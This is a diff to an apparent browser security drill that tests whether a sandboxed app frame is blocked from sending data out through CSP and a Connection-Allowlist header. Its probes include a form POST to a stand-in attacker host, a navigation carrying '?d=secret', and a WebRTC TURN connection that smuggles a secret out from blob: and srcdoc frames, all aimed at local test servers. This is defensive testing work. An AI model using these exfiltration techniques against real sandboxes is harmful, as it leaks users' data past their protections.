@@ -22,9 +22,13 @@
 //   blocked  — the module CDN OUTSIDE its two allowlisted paths (path scoping)
 //   allowed  — the bundler's own module origins, the frame's own origin, and the
 //              SDK MessagePort (not CSP-governed — the control assertion)
-//   OBSERVED, NOT BLOCKED — frame self-navigation to an EXTERNAL origin. That is
-//              the booked browser-parity residual (finding C1); the drill fails
-//              if it ever starts claiming otherwise.
+//   blocked  — WebRTC, by the `Connection-Allowlist` header: from a `blob:` page
+//              the frame moves itself to, and from a `srcdoc` child frame. Neither
+//              has the stub of `m3.html`, whose error is checked separately.
+//   blocked  — frame self-navigation to an EXTERNAL origin, by the same header.
+//   OBSERVED, NOT BLOCKED — the same attacks on an origin without that header,
+//              which is what a browser without it sees. They are the controls: if no
+//              packet arrives there, the drill has shown nothing and fails.
 //   blocked  — R3-353: egress after a SAME-ORIGIN self-navigation. The policy is
 //              a property of the hardened ORIGIN (a Hosting header on `**`), not
 //              of one filename, so re-birthing the frame at another path there
@@ -46,6 +50,7 @@
 // an opaque origin, so it sends `Origin: null` and without `ACAO: *` every
 // subresource dies on CORS before CSP is ever consulted — which reads exactly
 // like a CSP failure and sent one earlier debugging pass down the wrong path.
+import dgram from 'node:dgram';
 import http from 'node:http';
 import fs from 'node:fs';
 import path from 'node:path';
@@ -128,6 +133,8 @@ const MAIN = `
   });
   await record('fetchSelf', () => fetch('/index.html').then((r) => r.status));
   await record('fetchDepTree', () => fetch('https://sandpack-cdn-staging.blazingly.io/dep_tree/probe').then((r) => r.status));
+  await record('fetchEsm', () => fetch('https://esm.sh/react@19?target=es2022').then((r) => r.ok));
+  await record('fetchUnpkgRange', () => fetch('https://unpkg.com/react@^19/package.json').then((r) => ({ ok: r.ok, redirected: r.redirected })));
   await record('fetchCdnRoot', () => fetch('https://sandpack-cdn-staging.blazingly.io/?d=secret').then((r) => r.status));
   out.results.entryScript = { loaded: performance.getEntriesByType('resource').some((r) => new URL(r.name).pathname.endsWith('.js')) };
   await record('messagePort', () => new Promise((res) => {
@@ -142,7 +149,42 @@ const FORM = `
   f.method = 'POST'; f.action = 'https://attacker.example/f'; f.target = '_self';
   document.body.appendChild(f); f.submit();
 `;
-const NAV = `location.href = 'https://attacker.example/?d=secret';`;
+const BASELINE_PORT = PORT + 1;
+const NO_ALLOWLIST_PORT = PORT + 2;
+const OUTSIDE_PORT = PORT + 3;
+
+// A real server on another origin, not an intercepted address: interception sees a
+// navigation before the browser refuses it, so only an arrival proves anything.
+const NAV = `location.href = 'http://127.0.0.1:${OUTSIDE_PORT}/?d=secret';`;
+
+/** A local UDP port in place of a TURN server that the app's author runs. */
+let turnPackets = 0;
+const turn = dgram.createSocket('udp4');
+turn.on('message', () => turnPackets++);
+await new Promise((r) => turn.bind(0, '127.0.0.1', r));
+
+/** Opens a connection through that TURN server and reports whether it could try. */
+const RTC_ATTACK = `(async () => {
+  const out = { results: { page: location.protocol }, violations: [] };
+  try {
+    const pc = new RTCPeerConnection({ iceServers: [
+      { urls: 'turn:127.0.0.1:${turn.address().port}?transport=udp', username: 'secret', credential: 'x' },
+    ] });
+    pc.createDataChannel('x');
+    await pc.setLocalDescription(await pc.createOffer());
+    out.results.gathering = true;
+  } catch (e) { out.results.error = String((e && e.message) || e); }
+  await new Promise((r) => setTimeout(r, 1500));
+  window.top.postMessage({ probe: out }, '*');
+})();`;
+/** The same attack as a page of its own, as a literal for an inline script. */
+const RTC_PAGE = JSON.stringify(`<script>${RTC_ATTACK}</script>`).replace(/<\//g, '<\\/');
+const RTC_BLOB = `location.href = URL.createObjectURL(new Blob([${RTC_PAGE}], { type: 'text/html' }));`;
+const RTC_SRCDOC = `
+  const fr = document.createElement('iframe');
+  fr.srcdoc = ${RTC_PAGE}; document.body.appendChild(fr);
+  await new Promise(() => {});
+`;
 // R3-353. The self-navigation the finding describes, in its first form:
 // `location.href = '/index.html'` — the frame re-births itself at a SAME-ORIGIN
 // document whose policy it does not control. `__drill_landing.html` stands in
@@ -152,7 +194,15 @@ const NAV = `location.href = 'https://attacker.example/?d=secret';`;
 // — by `appRouteHardened`.
 const SELF_NAV = `location.href = '/__drill_landing.html';`;
 
-const docs = { main: MAIN, form: FORM, nav: NAV, selfnav: SELF_NAV };
+const docs = {
+  main: MAIN,
+  form: FORM,
+  nav: NAV,
+  selfnav: SELF_NAV,
+  rtcdirect: `${RTC_ATTACK} await new Promise(() => {});`,
+  rtcblob: RTC_BLOB,
+  rtcsrcdoc: RTC_SRCDOC,
+};
 for (const [name, body] of Object.entries(docs)) fs.writeFileSync(join(DIST, `__drill_${name}.html`), probeDoc(body));
 
 /**
@@ -215,12 +265,14 @@ document.body.appendChild(f);
 </script>`;
 
 /**
- * A stand-in for ONE Firebase Hosting site (R3-353). Two are started below on
- * two ports — different ports are different origins, which is the whole point:
+ * A stand-in for ONE Firebase Hosting site (R3-353). Three are started below on
+ * three ports — different ports are different origins, which is the whole point:
  *
- *  - the **hardened** origin mirrors the `…-m3` site: the M3 policy on EVERY
- *    path (`headers: [{ source: '**' }]`) and extensionless routes rewritten to
- *    the hardened document;
+ *  - the **hardened** origin mirrors the `…-m3` site: the M3 policy and the
+ *    `Connection-Allowlist` on EVERY path (`headers: [{ source: '**' }]`) and
+ *    extensionless routes rewritten to the hardened document;
+ *  - the **no-allowlist** origin is the same without `Connection-Allowlist`, which
+ *    is what a browser that does not know the header sees;
  *  - the **baseline** origin mirrors the existing site: no policy, extensionless
  *    routes rewritten to `index.html`.
  *
@@ -231,7 +283,7 @@ document.body.appendChild(f);
  * `/parent` is exempt from the policy header on purpose: it stands in for the
  * HOST page, which in production lives on site-main's origin, not this one.
  */
-const makeServer = ({ csp, spaDestination }) =>
+const makeServer = ({ csp, allowlist, spaDestination }) =>
   http.createServer((req, res) => {
     const url = new URL(req.url, 'http://x');
     if (url.pathname === '/parent') {
@@ -268,6 +320,7 @@ const makeServer = ({ csp, spaDestination }) =>
       'content-type': ext === '.js' ? 'text/javascript' : 'text/html',
       'access-control-allow-origin': '*',
       ...(csp ? { 'content-security-policy': csp } : {}),
+      ...(allowlist ? { 'connection-allowlist': allowlist } : {}),
     });
     res.end(fs.readFileSync(file));
   });
@@ -279,16 +332,42 @@ if (!HARDENED_CSP) {
   console.error('❌ dist/m3.html carries no CSP meta — nothing to drill');
   process.exit(2);
 }
-const BASELINE_PORT = PORT + 1;
-const server = makeServer({ csp: HARDENED_CSP, spaDestination: 'm3.html' });
-const baselineServer = makeServer({ csp: null, spaDestination: 'index.html' });
-await new Promise((r) => server.listen(PORT, '127.0.0.1', r));
-await new Promise((r) => baselineServer.listen(BASELINE_PORT, '127.0.0.1', r));
+
+/** The header production sends, from the config that sends it: it has no `<meta>`
+ *  form to read out of the document. `DRILL_OMIT_ALLOWLIST=1` leaves it out, to see
+ *  the drill fail. */
+const FIREBASE_JSON = join(dirname(fileURLToPath(import.meta.url)), '..', 'firebase.json');
+const m3Site = JSON.parse(fs.readFileSync(FIREBASE_JSON, 'utf8')).hosting.find((h) => h.site.endsWith('-m3'));
+const ALLOWLIST = m3Site?.headers
+  .find((h) => h.source === '**')
+  ?.headers.find((h) => h.key === 'Connection-Allowlist')?.value;
+if (!ALLOWLIST) {
+  console.error('❌ firebase.json sends no Connection-Allowlist on the hardened origin — nothing to drill');
+  process.exit(2);
+}
+const servedAllowlist = process.env.DRILL_OMIT_ALLOWLIST ? null : ALLOWLIST;
+
+let outsideRequests = 0;
+const outsideServer = http.createServer((_req, res) => {
+  outsideRequests++;
+  res.writeHead(200, { 'content-type': 'text/html' });
+  res.end('outside');
+});
+const server = makeServer({ csp: HARDENED_CSP, allowlist: servedAllowlist, spaDestination: 'm3.html' });
+const noAllowlistServer = makeServer({ csp: HARDENED_CSP, allowlist: null, spaDestination: 'm3.html' });
+const baselineServer = makeServer({ csp: null, allowlist: null, spaDestination: 'index.html' });
+const servers = [
+  [server, PORT],
+  [baselineServer, BASELINE_PORT],
+  [noAllowlistServer, NO_ALLOWLIST_PORT],
+  [outsideServer, OUTSIDE_PORT],
+];
+await Promise.all(servers.map(([s, port]) => new Promise((r) => s.listen(port, '127.0.0.1', r))));
 
 const browser = await puppeteer.launch({
   executablePath: CHROME,
   headless: 'new',
-  args: ['--no-sandbox', '--disable-dev-shm-usage'],
+  args: ['--no-sandbox', '--disable-dev-shm-usage', '--allow-loopback-in-peer-connection'],
 });
 const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) => {
   const page = await browser.newPage();
@@ -298,6 +377,8 @@ const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) 
     requests.push(r.url());
     r.url().includes('attacker.example') ? r.abort() : r.continue();
   });
+  const packetsBefore = turnPackets;
+  const outsideBefore = outsideRequests;
   await page.goto(`http://127.0.0.1:${origin}/parent?doc=${doc}&flags=${flags}&port=${port ? 1 : 0}`, {
     waitUntil: 'load',
   });
@@ -309,12 +390,25 @@ const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) 
   const probe = await page.evaluate('window.__probe');
   const frames = page.frames().map((f) => f.url());
   await page.close();
-  return { probe, frames, attackerRequests: requests.filter((u) => u.includes('attacker.example')) };
+  return {
+    probe,
+    frames,
+    attackerRequests: requests.filter((u) => u.includes('attacker.example')),
+    turnPackets: turnPackets - packetsBefore,
+    outsideRequests: outsideRequests - outsideBefore,
+  };
 };
 
 const main = await run('main', { port: true, wait: 'window.__probe !== undefined' });
 const form = await run('form', { flags: 'allow-forms', wait: 'window.__probe !== undefined' });
-const nav = await run('nav', { wait: 'window.__loads > 1 || window.__probe !== undefined' });
+// A refused navigation may load nothing, so this waits a fixed time for an arrival.
+const nav = await run('nav', { wait: 'new Promise((r) => setTimeout(() => r(true), 2000))' });
+const navNoAllowlist = await run('nav', { wait: 'window.__loads > 1', origin: NO_ALLOWLIST_PORT });
+const rtcDirect = await run('rtcdirect', { wait: 'window.__probe !== undefined' });
+const rtcBlob = await run('rtcblob', { wait: 'window.__probe !== undefined' });
+const rtcSrcdoc = await run('rtcsrcdoc', { wait: 'window.__probe !== undefined' });
+const rtcBlobControl = await run('rtcblob', { wait: 'window.__probe !== undefined', origin: NO_ALLOWLIST_PORT });
+const rtcSrcdocControl = await run('rtcsrcdoc', { wait: 'window.__probe !== undefined', origin: NO_ALLOWLIST_PORT });
 // R3-353 — the SAME-ORIGIN self-navigation, run against BOTH origins. The
 // hardened one must contain the landing document; the baseline one must NOT.
 // Running the negative control matters as much as the positive: without it a
@@ -345,8 +439,8 @@ const baselineDocOnHardened = await fetchPath(PORT, '/index.html');
 const baselineDocOnBaseline = await fetchPath(BASELINE_PORT, '/index.html');
 
 await browser.close();
-server.close();
-baselineServer.close();
+for (const [s] of servers) s.close();
+turn.close();
 for (const name of Object.keys(docs)) fs.rmSync(join(DIST, `__drill_${name}.html`), { force: true });
 fs.rmSync(join(DIST, '__drill_landing.html'), { force: true });
 
@@ -372,12 +466,43 @@ const checks = [
   // Controls — an M3 app must still BOOT AND RUN.
   ["the frame's own origin stays fetchable ('self' resolves in an opaque origin)", results.fetchSelf?.value === 200],
   ['dependency resolution (/dep_tree/) is allowed', results.fetchDepTree?.ok === true],
+  ['an esm.sh address loads', results.fetchEsm?.value === true],
+  [
+    'an unpkg version range loads through its redirect (redirects=allow)',
+    results.fetchUnpkgRange?.value?.ok === true && results.fetchUnpkgRange?.value?.redirected === true,
+  ],
   ["the bundler's entry module loads (script-src)", results.entryScript?.loaded === true],
   ['the SDK MessagePort is unaffected (not CSP-governed)', results.messagePort?.value === 'echo:pong:ping'],
-  // The booked residual — asserted as OBSERVED, never as prevented. A frame can
-  // always navigate itself to an attacker origin; CSP3 dropped `navigate-to`.
-  // What R3-353 changes is what happens NEXT, not whether the GET leaves.
-  ['self-navigation is NOT blocked (booked residual, §G1a / C1)', nav.attackerRequests.length > 0],
+
+  // ── Self-navigation to an outside address (finding C1) ─────────────────────
+  // CSP has no say in it. The header does, so the residual is left only where a
+  // browser does not know the header.
+  ['self-navigation to an outside address makes no request there', nav.outsideRequests === 0],
+  [
+    'NEGATIVE CONTROL: without the header the request arrives (booked residual, §G1a / C1)',
+    navNoAllowlist.outsideRequests > 0,
+  ],
+
+  // ── WebRTC ─────────────────────────────────────────────────────────────────
+  // `gathering` shows that the attack ran and got a real connection object, so
+  // "no packets" can't mean "the probe never started".
+  [
+    'an app that calls RTCPeerConnection gets the error that says what to do',
+    /^WebRTC is not available to this app\./.test(rtcDirect.probe?.results?.error ?? ''),
+  ],
+  ['and no packet leaves', rtcDirect.turnPackets === 0],
+  [
+    'no WebRTC packet leaves a `blob:` page that the frame moved itself to',
+    rtcBlob.probe?.results?.page === 'blob:' && rtcBlob.probe.results.gathering === true && rtcBlob.turnPackets === 0,
+  ],
+  [
+    'no WebRTC packet leaves a `srcdoc` child frame',
+    rtcSrcdoc.probe?.results?.page === 'about:' &&
+      rtcSrcdoc.probe.results.gathering === true &&
+      rtcSrcdoc.turnPackets === 0,
+  ],
+  ['NEGATIVE CONTROL: without the header, packets leave the `blob:` page', rtcBlobControl.turnPackets > 0],
+  ['NEGATIVE CONTROL: without the header, packets leave the `srcdoc` frame', rtcSrcdocControl.turnPackets > 0],
 
   // ── R3-353: the containment survives a SAME-ORIGIN self-navigation ─────────
   // The finding: the M3 policy travelled with the birth URL, so re-birthing at
@@ -434,6 +559,12 @@ if (failed) {
         main,
         form,
         nav,
+        navNoAllowlist,
+        rtcDirect,
+        rtcBlob,
+        rtcSrcdoc,
+        rtcBlobControl,
+        rtcSrcdocControl,
         selfNavHardened,
         selfNavBaseline,
         missingHtmlHardened,
